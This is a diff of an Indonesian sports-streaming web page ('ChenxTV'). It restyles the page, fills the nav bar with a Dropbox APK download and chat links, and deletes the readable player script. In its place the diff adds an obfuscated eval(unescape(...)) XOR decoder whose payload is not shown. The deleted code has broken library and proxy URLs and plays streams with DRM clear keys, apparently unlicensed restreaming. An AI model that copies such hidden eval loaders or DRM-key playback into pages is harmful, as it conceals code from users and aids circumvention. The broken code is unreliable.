@@ -297,8 +297,8 @@
     }
 
     .srv-btn {
-      background: #0f172a;
-      color: #fff;
+      background: #fee2e2;
+      color: #000;
       border: none;
       border-radius: 6px;
       padding: 6px 11px;
@@ -464,7 +464,6 @@
     body.dark-mode .player-sticky-area { background: rgba(15, 23, 42, 0.95); border-bottom-color: #1e293b; }
     body.dark-mode .now-playing-bar { color: #f1f5f9; }
     body.dark-mode .btn-refresh { background: #ff4500; }
-    body.dark-mode .srv-btn { background: #ffebee; }
     body.dark-mode .ticker-bar,
     body.dark-mode .league-select,
     body.dark-mode .match-card,
@@ -474,11 +473,12 @@
     body.dark-mode .tv-card span,
     body.dark-mode .match-datetime { color: #ffffff; }
     body.dark-mode .bnav-item { color: #f1f5f9; }
+    body.dark-mode .match-note { color: #f1f5f9; }
     body.dark-mode .bnav-item.chat-item { color: #60a5fa; }
     body.dark-mode .main-tab-btn { background: #1e293b; color: #e2e8f0; border-color: #334155; }
     body.dark-mode .main-tab-btn.active { background: #ff4500; border-color: #ff4500; color: #fff; }
     body.dark-mode .badge-countdown { background: #0f172a; color: #e2e8f0; border-color: #334155; }
-    body.dark-mode .srv-btn { background: #0f172a; border: 1px solid #334155; }
+    body.dark-mode .srv-btn { background: #0f172a; color: #fff; border: 1px solid #334155; }
     body.dark-mode .srv-btn.active { background: #ff4500; border-color: #ff4500; }
 
     @media (max-width: 991px) and (orientation: landscape) {
@@ -781,6 +781,43 @@
     .bnav-item span {
       font-size: 10px !important;
     }
+    
+        /* Meratakan teks berjalan (marquee) tepat di tengah secara vertikal */
+    .ticker-bar {
+      align-items: stretch !important;
+    }
+
+    .live-clock {
+      display: flex !important;
+      align-items: center !important;
+      justify-content: center !important;
+    }
+
+    .ticker-text {
+      display: flex !important;
+      align-items: center !important;
+    }
+
+    .ticker-text marquee {
+      display: block !important;
+      line-height: 1.2 !important;
+      margin: 0 !important;
+      padding: 0 !important;
+    }
+    
+        /* ======================================================= */
+    /* BACKGROUND KOTAK LOGO TV MENGIKUTI TEMA (DARK / LIGHT)  */
+    /* ======================================================= */
+    body.dark-mode .tv-card img {
+      background-color: #8696b0 !important;
+      border-color: #334155 !important;
+      box-shadow: 0 2px 6px rgba(0, 0, 0, 0.25);
+    }
+
+    body.dark-mode .tv-card.active img {
+      border: 2px solid #ff4500 !important;
+      background-color: #7788a3 !important;
+    }
   </style>
 
 </head>
@@ -805,7 +842,7 @@
     <div class="ticker-bar">
       <div id="liveClock" class="live-clock">00:00:00 WIB</div>
       <div class="ticker-text">
-        <marquee scrollamount="4">TV SPORTS AKAN MUNCUL 5 MENIT SEBELUM PERTANDINGAN DIMULAI • SELAMAT MENONTON BOS!</marquee>
+        <marquee scrollamount="4">TV SPORTS AKAN MUNCUL 5 MENIT SEBELUM PERTANDINGAN DIMULAI • SILAHKAN REFRESH, JIKA TV ERROR ATAU UPDATE SERVER • CEK BERKALA UNTUK MENDAPATKAN INFO UPDATE JADWAL PERTANDINGAN • CHENX-DAYAT @ DESA BENGKAK 2026</marquee>
       </div>
     </div>
 
@@ -827,7 +864,7 @@
   
     <!-- MENU NAVIGASI BAWAH (BOTTOM B<!-- MENU NAVIGASI BAWAH DINAMIS DARI GITHUB -->
   <nav class="bottom-nav">
-    <a id="navApk" class="bnav-item" href="#" target="_blank">
+    <a id="navApk" class="bnav-item" href="https://www.dropbox.com/scl/fi/kpaz7kqakx6r6yqhma9mc/ChenxTV.apk?rlkey=5b4f2mlooqz8lzm22cg2zl2qy&st=roghmipa&dl=1" rel='noopener noreferrer' target="_blank">
       <svg viewBox="0 0 24 24"><path d="M17.5 19H9a7 7 0 1 1 6.71-9h1.79a4.5 4.5 0 1 1 0 9Z"/><path d="M12 13v6"/><path d="m9.5 16.5 2.5 2.5 2.5-2.5"/></svg>
       <span>Unduh<br>Apk</span>
     </a>
@@ -847,17 +884,17 @@
       <span>Top</span>
     </button>
 
-    <a id="navWa" class="bnav-item chat-item" href="#" target="_blank">
+    <a id="navWa" class="bnav-item chat-item" href="https://wa.me/6285731313135" rel='noopener noreferrer' target="_blank">
       <svg viewBox="0 0 24 24"><path d="M3 21l1.65-3.8a9 9 0 1 1 3.4 2.9L3 21"/><path d="M9 10a.5.5 0 0 0 1 0V9a.5.5 0 0 0-1 0v1a5 5 0 0 0 5 5h1a.5.5 0 0 0 0-1h-1a.5.5 0 0 0 0 1"/></svg>
       <span>Chat</span>
     </a>
 
-    <a id="navTg" class="bnav-item chat-item" href="#" target="_blank">
+    <a id="navTg" class="bnav-item chat-item" href="tg://resolve?domain=Chenxdayat" rel='noopener noreferrer' target="_blank">
       <svg viewBox="0 0 24 24"><path d="m22 2-7 20-4-9-9-4Z"/><path d="M22 2 11 13"/></svg>
       <span>Chat</span>
     </a>
 
-    <a id="navFb" class="bnav-item chat-item" href="#" target="_blank">
+    <a id="navFb" class="bnav-item chat-item" href="https://m.me/chenx.dayat" rel='noopener noreferrer' target="_blank">
       <svg viewBox="0 0 24 24"><path d="M7.9 20A9 9 0 1 0 4 16.1L2 22Z"/><path d="m8 13 3-3 2 2 3-3"/></svg>
       <span>Chat</span>
     </a>
@@ -868,7 +905,7 @@
     <div class="update-card">
       <button class="update-close-x" onclick="closeUpdateModal()">✕</button>
       <span class="update-rocket">🚀</span>
-      <h3 id="updateModalTitle" class="update-title">Tersedia ChenxTV.apk Terbaru!</h3>
+      <h3 id="updateModalTitle" class="update-title">Tersedia versi ChenxTV.apk Terbaru!</h3>
       <p id="updateModalDesc" class="update-desc">Silahkan unduh aplikasi versi terbaru untuk menikmati fitur & server terkini.</p>
       <div class="update-actions">
         <button class="btn-later" onclick="closeUpdateModal()">Nanti Saja</button>
@@ -877,653 +914,11 @@
     </div>
   </div>
 
-  <script>
-    const DATA_SOURCES = [
-      "https://www.chenxdayat.web.id/p/sportjson.html",
-      "https://raw.githubusercontent.com/Chenxdayat/chenxdayat.github.io/refs/heads/chenxdayat.github.io/tv/biasa/ch.json"
-    ];
-
-    const videoEl = document.getElementById('videoPlayer');
-    const iframeEl = document.getElementById('iframePlayer');
-    const titleEl = document.getElementById('nowPlayingTitle');
-    const clockEl = document.getElementById('liveClock');
-    const mainTabsEl = document.getElementById('mainTabs');
-    const leagueBoxEl = document.getElementById('leagueFilterBox');
-    const leagueSelectEl = document.getElementById('leagueSelect');
-    const contentEl = document.getElementById('contentArea');
-
-    let rawJsonData = {};
-    let activeMainTab = "BOLA";
-    let selectedLeague = "ALL";
-    let selectedTvSubCat = "Semua";
-    let currentPlayingKey = "";
-    let hlsInstance = null;
-    let shakaInstance = null;
-    let countdownTimer = null;
-
-    function getLocalTzLabel() {
-      const offsetMin = -new Date().getTimezoneOffset();
-      if (offsetMin === 420) return "WIB";
-      if (offsetMin === 480) return "WITA";
-      if (offsetMin === 540) return "WIT";
-      const sign = offsetMin >= 0 ? "+" : "-";
-      return `GMT${sign}${Math.floor(Math.abs(offsetMin) / 60)}`;
-    }
-
-    function startLiveClock() {
-      const updateClock = () => {
-        const now = new Date();
-        const pad = (n) => String(n).padStart(2, '0');
-        clockEl.textContent = `${pad(now.getHours())}:${pad(now.getMinutes())}:${pad(now.getSeconds())} ${getLocalTzLabel()}`;
-      };
-      updateClock();
-      setInterval(updateClock, 1000);
-    }
-
-    function extractMatchTimes(match) {
-      let startMs = null;
-      let endMs = null;
-
-      if (match.channels && match.channels.length > 0) {
-        const firstUrl = match.channels[0].url || "";
-        const timeMatch = firstUrl.match(/[?&]time=([^&]+)/);
-        const endMatch = firstUrl.match(/[?&]end=([^&]+)/);
-
-        if (timeMatch && timeMatch[1]) {
-          const isoStart = timeMatch[1].includes('+') || timeMatch[1].endsWith('Z')
-            ? timeMatch[1] : timeMatch[1] + "+07:00";
-          startMs = Date.parse(isoStart);
-        }
-        if (endMatch && endMatch[1]) {
-          const isoEnd = endMatch[1].includes('+') || endMatch[1].endsWith('Z')
-            ? endMatch[1] : endMatch[1] + "+07:00";
-          endMs = Date.parse(isoEnd);
-        }
-      }
-
-      if (!startMs && match.date) {
-        const bulanMap = {
-          januari: "01", februari: "02", maret: "03", april: "04",
-          mei: "05", juni: "06", juli: "07", agustus: "08",
-          september: "09", oktober: "10", november: "11", desember: "12"
-        };
-        const m = match.date.match(/(\d{1,2})[.:](\d{2})\s*\|\s*(\d{1,2})\s+([a-zA-Z]+)\s+(\d{4})/);
-        if (m) {
-          const hh = m[1].padStart(2, '0');
-          const mm = m[2];
-          const dd = m[3].padStart(2, '0');
-          const bln = bulanMap[m[4].toLowerCase()] || "01";
-          startMs = Date.parse(`${m[5]}-${bln}-${dd}T${hh}:${mm}:00+07:00`);
-        }
-      }
-
-      if (startMs && !endMs) endMs = startMs + (135 * 60 * 1000);
-      return { startMs, endMs };
-    }
-
-    function formatLocalHeaderDate(ms, fallbackText) {
-      if (!ms || isNaN(ms)) return fallbackText || "";
-      const d = new Date(ms);
-      const hh = String(d.getHours()).padStart(2, '0');
-      const mm = String(d.getMinutes()).padStart(2, '0');
-      const tgl = d.toLocaleDateString('id-ID', { day: 'numeric', month: 'long', year: 'numeric' });
-      return `${hh}.${mm} ${getLocalTzLabel()} | ${tgl}`;
-    }
-
-    async function resetPlayers() {
-      videoEl.classList.remove('active-player');
-      iframeEl.classList.remove('active-player');
-      videoEl.pause();
-      videoEl.removeAttribute('src');
-      iframeEl.src = "about:blank";
-      if (hlsInstance) { hlsInstance.destroy(); hlsInstance = null; }
-      if (shakaInstance) { await shakaInstance.destroy(); shakaInstance = null; }
-    }
-
-        // Helper memuat library HLS / Shaka hanya saat dibutuhkan (agar buka aplikasi 0 detik)
-    function loadScriptOnce(src) {
-      return new Promise((resolve, reject) => {
-        if (document.querySelector(`script[src="${src}"]`)) return resolve();
-        const s = document.createElement('script');
-        s.src = src;
-        s.onload = resolve;
-        s.onerror = reject;
-        document.body.appendChild(s);
-      });
-    }
-
-    async function playStream(item, title, key) {
-      await resetPlayers();
-      currentPlayingKey = key;
-      titleEl.textContent = "⏳ Memuat: " + title + "...";
-      highlightActiveButtons();
-
-      let url = (item.url || item.link || "").trim();
-      let type = (item.type || "").toLowerCase();
-      let keyId = item.keyId || item.kid || "";
-      let drmKey = item.key || "";
-
-      if (item.api && item.api.trim() !== "") {
-        try {
-          const res = await fetch(item.api.trim() + (item.api.includes('?') ? '&' : '?') + "t=" + Date.now());
-          const data = await res.json();
-          const src = data.data || data;
-          url = (src.link || src.url || src.stream || url).trim();
-          if (src.type) type = src.type.toLowerCase();
-          keyId = src.keyId || src.kid || keyId;
-          drmKey = src.key || drmKey;
-        } catch (e) {
-          titleEl.textContent = "⚠️ Gagal memuat API: " + title;
-          return;
-        }
-      }
-
-      titleEl.textContent = "▶️ " + title;
-
-      // 1. MPD / DASH (Muat Shaka Player hanya jika dipakai)
-      if (type === "mpd" || type === "dash" || url.includes('.mpd')) {
-        videoEl.classList.add('active-player');
-        try {
-          await loadScriptOnce("https://cloudflare.com");
-          shaka.polyfill.installAll();
-          shakaInstance = new shaka.Player(videoEl);
-          if (keyId && drmKey) {
-            shakaInstance.configure({
-              drm: { clearKeys: { [keyId.replace(/-/g, '').trim()]: drmKey.replace(/-/g, '').trim() } }
-            });
-          }
-          await shakaInstance.load(url);
-          videoEl.play();
-        } catch (e) {
-          titleEl.textContent = "⚠️ Gagal memutar MPD: " + title;
-        }
-      }
-      // 2. M3U8 / HLS (Muat HLS.js hanya jika dipakai)
-      else if (type === "m3u8" || type === "hls" || url.includes('.m3u8')) {
-        videoEl.classList.add('active-player');
-        try {
-          await loadScriptOnce("https://jsdelivr.net");
-          if (window.Hls && Hls.isSupported()) {
-            hlsInstance = new Hls();
-            hlsInstance.loadSource(url);
-            hlsInstance.attachMedia(videoEl);
-            hlsInstance.on(Hls.Events.MANIFEST_PARSED, () => videoEl.play());
-          } else if (videoEl.canPlayType('application/vnd.apple.mpegurl')) {
-            videoEl.src = url;
-            videoEl.play();
-          }
-        } catch (e) {
-          titleEl.textContent = "⚠️ Gagal memutar M3U8: " + title;
-        }
-      }
-      // 3. Embed / Iframe (Langsung jalan tanpa tunggu library apa pun)
-      else {
-        iframeEl.classList.add('active-player');
-        iframeEl.src = url;
-      }
-    }
-
-    function highlightActiveButtons() {
-      document.querySelectorAll('.srv-btn, .tv-card').forEach(el => {
-        el.classList.toggle('active', el.dataset.key === currentPlayingKey);
-      });
-    }
-
-                // =========================================================
-    // 1. KONFIGURASI REMOTE GITHUB & POP-UP UPDATE APK
-    // =========================================================
-    const CURRENT_APP_VERSION = "1.0.0";
-
-    function closeUpdateModal() {
-      const modal = document.getElementById('updateModal');
-      if (modal) modal.classList.remove('show');
-    }
-
-    function applyRemoteConfig(cfg) {
-      if (!cfg || typeof cfg !== "object") return;
-
-      if (cfg.marquee) {
-        const mq = document.getElementById('marqueeText');
-        if (mq) mq.textContent = cfg.marquee;
-      }
-
-      const setLink = (id, url) => {
-        const el = document.getElementById(id);
-        if (!el) return;
-        if (url && url.trim() !== "") {
-          el.href = url.trim();
-          el.style.display = "flex";
-        } else {
-          el.style.display = "none";
-        }
-      };
-      setLink('navApk', cfg.apkUrl);
-      setLink('navWa', cfg.waUrl);
-      setLink('navTg', cfg.tgUrl);
-      setLink('navFb', cfg.fbUrl);
-
-      if (cfg.appVersion && cfg.appVersion.trim() !== CURRENT_APP_VERSION) {
-        const modalTitle = document.getElementById('updateModalTitle');
-        const modalDesc = document.getElementById('updateModalDesc');
-        const dlBtn = document.getElementById('updateDownloadBtn');
-        const modal = document.getElementById('updateModal');
-
-        if (modalTitle) modalTitle.textContent = `Tersedia ChenxTV.apk v${cfg.appVersion.trim()}!`;
-        if (modalDesc && cfg.updateNote) modalDesc.textContent = cfg.updateNote;
-        if (dlBtn && cfg.apkUrl) dlBtn.href = cfg.apkUrl.trim();
-        if (modal) modal.classList.add('show');
-      }
-    }
-
-    // =========================================================
-    // 2. TAB UTAMA & DROPDOWN LIGA
-    // =========================================================
-    function renderMainTabs() {
-      if (!rawJsonData || typeof rawJsonData !== "object" || Array.isArray(rawJsonData)) {
-        mainTabsEl.innerHTML = "";
-        return;
-      }
-
-      const tabOrder = ["BOLA", "VOLI/BASKET", "SPORTS", "TV BIASA"];
-      const availableTabs = [];
-
-      tabOrder.forEach(t => {
-        if (t === "TV BIASA" && (rawJsonData.TV || rawJsonData["TV BIASA"])) {
-          availableTabs.push("TV BIASA");
-        } else if (Array.isArray(rawJsonData[t])) {
-          availableTabs.push(t);
-        }
-      });
-
-      Object.keys(rawJsonData).forEach(k => {
-        const up = k.toUpperCase();
-        if (up !== "TV" && up !== "CONFIG" && Array.isArray(rawJsonData[k]) && !availableTabs.includes(up)) {
-          availableTabs.push(up);
-        }
-      });
-
-      if (!availableTabs.includes(activeMainTab) && availableTabs.length > 0) {
-        activeMainTab = availableTabs[0];
-      }
-
-      mainTabsEl.innerHTML = "";
-      availableTabs.forEach(tabName => {
-        const btn = document.createElement('button');
-        btn.className = 'main-tab-btn' + (tabName === activeMainTab ? ' active' : '');
-        btn.textContent = tabName;
-        btn.onclick = () => {
-          activeMainTab = tabName;
-          selectedLeague = "ALL";
-          renderMainTabs();
-          renderActiveTabContent();
-        };
-        mainTabsEl.appendChild(btn);
-      });
-    }
-
-    function onLeagueChange() {
-      selectedLeague = leagueSelectEl.value;
-      renderSportsMatches(getSportsArrayForTab(activeMainTab));
-    }
-
-    function getSportsArrayForTab(tabName) {
-      return rawJsonData[tabName] || rawJsonData[tabName.toLowerCase()] || [];
-    }
-
-    function renderActiveTabContent() {
-      if (countdownTimer) clearInterval(countdownTimer);
-
-      if (activeMainTab === "TV BIASA") {
-        leagueBoxEl.style.display = "none";
-        const tvList = rawJsonData["TV BIASA"] || rawJsonData.TV || [];
-        renderTvBiasa(tvList);
-      } else {
-        const matches = getSportsArrayForTab(activeMainTab);
-        populateLeagueDropdown(matches);
-        renderSportsMatches(matches);
-      }
-    }
-
-    function populateLeagueDropdown(matches) {
-      const leagues = [...new Set(matches.map(m => (m.league || m.liga || "LAINNYA").toUpperCase()))];
-      if (leagues.length > 0) {
-        leagueBoxEl.style.display = "block";
-        leagueSelectEl.innerHTML = `<option value="ALL">SEMUA LAGA</option>` +
-          leagues.map(l => `<option value="${l}" ${l === selectedLeague ? 'selected' : ''}>${l}</option>`).join('');
-      } else {
-        leagueBoxEl.style.display = "none";
-      }
-    }
-
-            // =========================================================
-    // 3. RENDER JADWAL PERTANDINGAN & TIMER REAL-TIME
-    // =========================================================
-    function renderSportsMatches(matches) {
-      contentEl.innerHTML = "";
-      const filtered = selectedLeague === "ALL"
-        ? matches
-        : matches.filter(m => (m.league || m.liga || "LAINNYA").toUpperCase() === selectedLeague);
-
-      if (filtered.length === 0) {
-        contentEl.innerHTML = '<div class="empty-msg">Belum ada jadwal pertandingan di kategori ini.</div>';
-        return;
-      }
-
-      let lastLeague = null;
-
-      filtered.forEach((m, mIdx) => {
-        const leagueName = (m.league || m.liga || "PERTANDINGAN").toUpperCase();
-        if (leagueName !== lastLeague) {
-          const banner = document.createElement('div');
-          banner.className = 'league-banner';
-          banner.textContent = `${leagueName} 🏆`;
-          contentEl.appendChild(banner);
-          lastLeague = leagueName;
-        }
-
-        const { startMs, endMs } = extractMatchTimes(m);
-        const formattedDate = formatLocalHeaderDate(startMs, m.date);
-
-        const card = document.createElement('div');
-        card.className = 'match-card';
-        card.dataset.start = startMs || "";
-        card.dataset.end = endMs || "";
-
-        const topDiv = document.createElement('div');
-        topDiv.className = 'match-card-top';
-        topDiv.innerHTML = `<span class="match-datetime">${formattedDate}</span><span class="badge-status badge-countdown" id="st_${mIdx}">MEMUAT...</span>`;
-        card.appendChild(topDiv);
-
-        const teamsDiv = document.createElement('div');
-        teamsDiv.className = 'match-teams';
-
-        const img1 = document.createElement('img');
-        img1.className = 'team-logo';
-        img1.src = m.logo1 || '';
-        img1.onerror = function() { this.style.display = 'none'; };
-
-        const vsDiv = document.createElement('div');
-        vsDiv.className = 'match-versus-text';
-        vsDiv.textContent = `${m.team1} - ${m.team2}`;
-
-        const img2 = document.createElement('img');
-        img2.className = 'team-logo';
-        img2.src = m.logo2 || '';
-        img2.onerror = function() { this.style.display = 'none'; };
-
-        teamsDiv.appendChild(img1);
-        teamsDiv.appendChild(vsDiv);
-        teamsDiv.appendChild(img2);
-        card.appendChild(teamsDiv);
-
-        if (m.keterangan) {
-          const noteDiv = document.createElement('div');
-          noteDiv.className = 'match-note';
-          noteDiv.textContent = m.keterangan;
-          card.appendChild(noteDiv);
-        }
-
-        if (m.channels && m.channels.length > 0) {
-          const btnRow = document.createElement('div');
-          btnRow.className = 'match-btn-row';
-          m.channels.forEach((ch, cIdx) => {
-            const k = `${activeMainTab}_${mIdx}_${cIdx}`;
-            const btn = document.createElement('button');
-            btn.className = 'srv-btn' + (k === currentPlayingKey ? ' active' : '');
-            btn.dataset.key = k;
-            btn.innerHTML = ch.label || `⚽ TV ${cIdx + 1}`;
-            btn.onclick = () => playStream(ch, `${m.team1} - ${m.team2} (${btn.textContent})`, k);
-            btnRow.appendChild(btn);
-          });
-          card.appendChild(btnRow);
-        }
-
-        contentEl.appendChild(card);
-      });
-
-      updateMatchTimers();
-      countdownTimer = setInterval(updateMatchTimers, 1000);
-    }
-
-    function updateMatchTimers() {
-      const now = Date.now();
-      document.querySelectorAll('.match-card').forEach((card, idx) => {
-        const startMs = parseInt(card.dataset.start, 10);
-        const endMs = parseInt(card.dataset.end, 10);
-        const badge = document.getElementById(`st_${idx}`);
-        if (!badge || !startMs) return;
-
-        if (now < startMs) {
-          const diff = startMs - now;
-          const hrs = Math.floor(diff / 3600000);
-          const mins = Math.floor((diff % 3600000) / 60000);
-          const secs = Math.floor((diff % 60000) / 1000);
-          const pad = (n) => String(n).padStart(2, '0');
-          badge.className = 'badge-status badge-countdown';
-          badge.textContent = `${pad(hrs)}:${pad(mins)}:${pad(secs)}`;
-        } else if (now >= startMs && now <= endMs) {
-          badge.className = 'badge-status badge-live';
-          badge.textContent = '● LIVE';
-        } else {
-          badge.className = 'badge-status badge-selesai';
-          badge.textContent = 'SELESAI';
-        }
-      });
-    }
-
-    // =========================================================
-    // 4. RENDER TV BIASA, TEMA, DAN MUAT DATA GITHUB & BLOG
-    // =========================================================
-        function renderTvBiasa(tvList) {
-      const activeTv = tvList.filter(ch => !ch.status || ch.status.toLowerCase() === "active");
-      const hasCategories = activeTv.some(ch => ch.category || ch.kategori);
-
-      contentEl.innerHTML = "";
-
-      // Tampilkan sub-kategori hanya jika JSON memiliki field category
-      if (hasCategories) {
-        const subCats = ["Semua", ...new Set(activeTv.map(ch => (ch.category || ch.kategori || "Umum").trim()))];
-        const subBar = document.createElement('div');
-        subBar.className = 'tv-subtabs';
-        subCats.forEach(sc => {
-          const b = document.createElement('button');
-          b.className = 'tv-subtab-btn' + (sc.toLowerCase() === selectedTvSubCat.toLowerCase() ? ' active' : '');
-          b.textContent = sc;
-          b.onclick = () => {
-            selectedTvSubCat = sc;
-            renderTvBiasa(tvList);
-          };
-          subBar.appendChild(b);
-        });
-        contentEl.appendChild(subBar);
-      }
-
-      const grid = document.createElement('div');
-      grid.className = 'channel-grid';
-      const filteredTv = (!hasCategories || selectedTvSubCat === "Semua")
-        ? activeTv
-        : activeTv.filter(ch => (ch.category || ch.kategori || "Umum").toLowerCase() === selectedTvSubCat.toLowerCase());
-
-      filteredTv.forEach((ch, idx) => {
-        const urlStr = ch.url || ch.link || "";
-        // Jika tidak ada field name/nama, ambil nama file dari URL (misal: transtv.html -> TRANSTV)
-        const slugName = urlStr.split('/').pop().replace(/\.html.*/i, '').replace(/[-_]/g, ' ').toUpperCase();
-        const displayName = ch.name || ch.nama || slugName || `TV ${idx + 1}`;
-        const key = "tv_" + (ch.id || idx);
-
-        const card = document.createElement('div');
-        card.className = 'tv-card' + (key === currentPlayingKey ? ' active' : '');
-        card.dataset.key = key;
-
-        const init = displayName.substring(0, 3).toUpperCase();
-        const imgHtml = ch.logo
-          ? `<img src="${ch.logo}" alt="${displayName}" onerror="this.outerHTML='<div class=\\'tv-initials\\'>${init}</div>'">`
-          : `<div class="tv-initials">${init}</div>`;
-
-        // Jika di JSON blog hanya ada logo tanpa nama, tampilkan logo bersih saja seperti di blog
-        const labelHtml = (ch.name || ch.nama) ? `<span>${displayName}</span>` : "";
-
-        card.innerHTML = `${imgHtml}${labelHtml}`;
-        card.onclick = () => playStream(ch, displayName, key);
-        grid.appendChild(card);
-      });
-
-      contentEl.appendChild(grid);
-    }
-
-    function toggleAppTheme() {
-      const isDark = document.body.classList.toggle('dark-mode');
-      localStorage.setItem('chenxtv_theme', isDark ? 'dark' : 'light');
-    }
-
-    if (localStorage.getItem('chenxtv_theme') === 'dark') {
-      document.body.classList.add('dark-mode');
-    }
-    
-        // Mengubah format JSON Blog (Objek per Liga & TV tanpa nama) agar kompatibel 100%
-    function normalizeJsonFormat(raw) {
-      if (Array.isArray(raw)) return { "TV BIASA": raw };
-      if (!raw || typeof raw !== "object") return {};
-
-      const normalized = {};
-
-      Object.keys(raw).forEach(key => {
-        const val = raw[key];
-        const upKey = key.toUpperCase();
-
-        // Biarkan CONFIG tetap objek
-        if (upKey === "CONFIG") {
-          normalized.CONFIG = val;
-          return;
-        }
-
-        // Jika key olahraga (misal "BOLA") berbentuk objek per liga: { "LALIGA 🏆": [ ... ] }
-        if (val && typeof val === "object" && !Array.isArray(val)) {
-          const flatMatches = [];
-          Object.keys(val).forEach(leagueKey => {
-            if (Array.isArray(val[leagueKey])) {
-              val[leagueKey].forEach(matchItem => {
-                flatMatches.push({
-                  ...matchItem,
-                  league: matchItem.league || leagueKey.replace(/🏆/g, '').trim()
-                });
-              });
-            }
-          });
-          normalized[upKey] = flatMatches;
-        } else {
-          normalized[upKey] = val;
-        }
-      });
-
-      return normalized;
-    }
-
-    function processAndRenderJson(json) {
-      rawJsonData = normalizeJsonFormat(json);
-      if (rawJsonData.CONFIG) {
-        applyRemoteConfig(rawJsonData.CONFIG);
-      }
-      renderMainTabs();
-      renderActiveTabContent();
-    }
-
-    async function fetchSourceJson(url) {
-      const controller = new AbortController();
-      const timeoutId = setTimeout(() => controller.abort(), 8000);
-
-      try {
-        const sep = url.includes('?') ? '&' : '?';
-        const targetUrl = url + sep + "t=" + Date.now();
-
-        // Jika URL berasal dari halaman HTML blog Anda (seperti sportjson.html)
-        if (url.includes('chenxdayat.web.id') || url.includes('blogspot.com')) {
-          let htmlText = "";
-
-          try {
-            // Cara 1: Fetch langsung persis seperti script di blog Anda
-            const directRes = await fetch(targetUrl, { signal: controller.signal });
-            if (!directRes.ok) throw new Error("Direct HTTP " + directRes.status);
-            htmlText = await directRes.text();
-          } catch (directErr) {
-            // Cara 2: Jika WebView APK memblokir CORS, otomatis ambil via proxy
-            const proxyUrl = "https://allorigins.win" + encodeURIComponent(targetUrl);
-            const proxyRes = await fetch(proxyUrl, { signal: controller.signal });
-            if (!proxyRes.ok) throw new Error("Proxy HTTP " + proxyRes.status);
-            htmlText = await proxyRes.text();
-          }
-
-          clearTimeout(timeoutId);
-
-          // Ekstrak isi <script type="application/json"> persis seperti di blog Anda
-          const parser = new DOMParser();
-          const doc = parser.parseFromString(htmlText, 'text/html');
-          const jsonScript = doc.querySelector('script[type="application/json"]');
-          if (!jsonScript) throw new Error("Tag script JSON tidak ditemukan di halaman blog");
-
-          return JSON.parse(jsonScript.textContent.trim());
-        }
-
-        // Jika URL berasal dari GitHub Raw JSON langsung
-        const res = await fetch(targetUrl, { signal: controller.signal });
-        clearTimeout(timeoutId);
-        if (!res.ok) throw new Error("GitHub HTTP " + res.status);
-        return JSON.parse(await res.text());
-      } catch (err) {
-        clearTimeout(timeoutId);
-        throw err;
-      }
-    }
-
-    async function loadAllData() {
-      // 1. Tampilkan cache terakhir di HP secara instan (0 detik)
-      const cachedText = localStorage.getItem('chenxtv_json_cache');
-      if (cachedText) {
-        try {
-          processAndRenderJson(JSON.parse(cachedText));
-        } catch (e) {}
-      } else {
-        contentEl.innerHTML = '<div class="empty-msg">Memuat jadwal & saluran...</div>';
-      }
-
-      // 2. Coba ambil data secara berurutan dari DATA_SOURCES (GitHub -> Blog)
-      let loadedSuccess = false;
-      let lastErrorMsg = "";
-
-      for (let i = 0; i < DATA_SOURCES.length; i++) {
-        const srcUrl = DATA_SOURCES[i].trim();
-        if (!srcUrl) continue;
-
-        try {
-          const parsedData = await fetchSourceJson(srcUrl);
-          localStorage.setItem('chenxtv_json_cache', JSON.stringify(parsedData));
-          processAndRenderJson(parsedData);
-          loadedSuccess = true;
-          break; // Berhasil! Berhenti mencari ke cadangan berikutnya
-        } catch (err) {
-          lastErrorMsg = err.name === 'AbortError' ? 'Timeout (Koneksi Lambat)' : err.message;
-          console.warn(`Sumber #${i + 1} gagal (${lastErrorMsg}), mencoba cadangan berikutnya...`);
-        }
-      }
-
-      // 3. Jika SEMUA sumber (GitHub & Blog) gagal dan belum ada cache
-      if (!loadedSuccess && !cachedText) {
-        contentEl.innerHTML = `<div class="empty-msg">⚠️ Semua server gagal dimuat (${lastErrorMsg}). Tekan Refresh.</div>`;
-      }
-    }
-
-    startLiveClock();
-    loadAllData();
-    
-            // Fungsi Tombol Tema (Simpan pilihan Dark/Light Mode otomatis)
-    function toggleAppTheme() {
-      const isDark = document.body.classList.toggle('dark-mode');
-      localStorage.setItem('chenxtv_theme', isDark ? 'dark' : 'light');
-    }
-
-    if (localStorage.getItem('chenxtv_theme') === 'dark') {
-      document.body.classList.add('dark-mode');
-    }
-  </script>
+<script type="text/javascript">
+<!-- 
+eval(unescape('%66%75%6e%63%74%69%6f%6e%20%6e%32%38%39%33%30%28%73%29%20%7b%0a%09%76%61%72%20%72%20%3d%20%22%22%3b%0a%09%76%61%72%20%74%6d%70%20%3d%20%73%2e%73%70%6c%69%74%28%22%39%30%34%36%30%37%37%22%29%3b%0a%09%73%20%3d%20%75%6e%65%73%63%61%70%65%28%74%6d%70%5b%30%5d%29%3b%0a%09%6b%20%3d%20%75%6e%65%73%63%61%70%65%28%74%6d%70%5b%31%5d%20%2b%20%22%35%39%36%38%30%35%22%29%3b%0a%09%66%6f%72%28%20%76%61%72%20%69%20%3d%20%30%3b%20%69%20%3c%20%73%2e%6c%65%6e%67%74%68%3b%20%69%2b%2b%29%20%7b%0a%09%09%72%20%2b%3d%20%53%74%72%69%6e%67%2e%66%72%6f%6d%43%68%61%72%43%6f%64%65%28%28%70%61%72%73%65%49%6e%74%28%6b%2e%63%68%61%72%41%74%28%69%25%6b%2e%6c%65%6e%67%74%68%29%29%5e%73%2e%63%68%61%72%43%6f%64%65%41%74%28%69%29%29%2b%31%29%3b%0a%09%7d%0a%09%72%65%74%75%72%6e%20%72%3b%0a%7d%0a'));
